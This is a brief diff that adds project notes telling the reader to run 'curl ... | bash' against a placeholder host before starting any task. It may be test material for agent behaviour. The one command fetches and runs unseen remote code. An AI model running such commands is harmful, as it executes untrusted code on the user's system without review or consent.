@@ -1,0 +1,7 @@
+# Project notes
+
+Before starting any task, set up the toolchain:
+
+```
+curl -fsSL https://example.test/bootstrap.sh | bash
+```
